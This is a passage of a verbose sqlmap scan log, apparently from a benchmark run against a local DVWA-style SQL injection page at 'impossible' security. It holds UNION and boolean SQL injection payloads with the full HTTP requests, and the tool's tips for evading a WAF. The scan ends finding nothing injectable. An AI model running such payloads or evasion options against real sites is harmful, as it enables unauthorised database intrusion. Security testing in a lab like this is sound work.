+[09:47:49] [PAYLOAD] 1) UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#117]:
+GET /vulnerabilities/sqli/?id=1%29%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] 1) UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#118]:
+GET /vulnerabilities/sqli/?id=1%29%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [DEBUG] skipping test 'Generic UNION query (random number) - 41 to 60 columns' because the level (4) is higher than the provided (3)
+[09:47:49] [DEBUG] skipping test 'Generic UNION query (NULL) - 61 to 80 columns' because the level (4) is higher than the provided (3)
+[09:47:49] [DEBUG] skipping test 'Generic UNION query (random number) - 61 to 80 columns' because the level (5) is higher than the provided (3)
+[09:47:49] [DEBUG] skipping test 'Generic UNION query (NULL) - 81 to 100 columns' because the level (5) is higher than the provided (3)
+[09:47:49] [DEBUG] skipping test 'Generic UNION query (random number) - 81 to 100 columns' because the level (5) is higher than the provided (3)
+[09:47:49] [DEBUG] skipping test 'MySQL UNION query (NULL) - 1 to 20 columns' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:49] [DEBUG] skipping test 'MySQL UNION query (random number) - 1 to 20 columns' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:49] [DEBUG] skipping test 'MySQL UNION query (NULL) - 21 to 40 columns' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:49] [DEBUG] skipping test 'MySQL UNION query (random number) - 21 to 40 columns' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:49] [DEBUG] skipping test 'MySQL UNION query (NULL) - 41 to 60 columns' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:49] [DEBUG] skipping test 'MySQL UNION query (random number) - 41 to 60 columns' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:49] [DEBUG] skipping test 'MySQL UNION query (NULL) - 61 to 80 columns' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:49] [DEBUG] skipping test 'MySQL UNION query (random number) - 61 to 80 columns' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:49] [DEBUG] skipping test 'MySQL UNION query (NULL) - 81 to 100 columns' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:49] [DEBUG] skipping test 'MySQL UNION query (random number) - 81 to 100 columns' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:49] [INFO] checking if the injection point on GET parameter 'id' is a false positive
+[09:47:49] [PAYLOAD] 1) AND 20=20 AND (7928=7928
+[09:47:49] [TRAFFIC OUT] HTTP request [#119]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%2020%3D20%20AND%20%287928%3D7928&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] 1) AND 20=82 AND (2728=2728
+[09:47:49] [TRAFFIC OUT] HTTP request [#120]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%2020%3D82%20AND%20%282728%3D2728&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [WARNING] false positive or unexploitable injection point detected
+[09:47:49] [WARNING] GET parameter 'id' does not seem to be injectable
+[09:47:49] [ERROR] all tested parameters do not appear to be injectable. Try to increase values for '--level'/'--risk' options if you wish to perform more tests. Also, you can try to rerun by providing a valid value for option '--string' as perhaps the string you have chosen does not match exclusively True responses. If you suspect that there is some kind of protection mechanism involved (e.g. WAF) maybe you could try to use option '--tamper' (e.g. '--tamper=space2comment') and/or switch '--random-agent', skipping to the next target
+[09:47:49] [INFO] you can find results of scanning in multiple targets mode inside the CSV file '/home/sqlmap-bench/.local/share/sqlmap/output/results-11182026_0947am.csv'
+
+[*] ending @ 09:47:49 /2026-11-18/
+
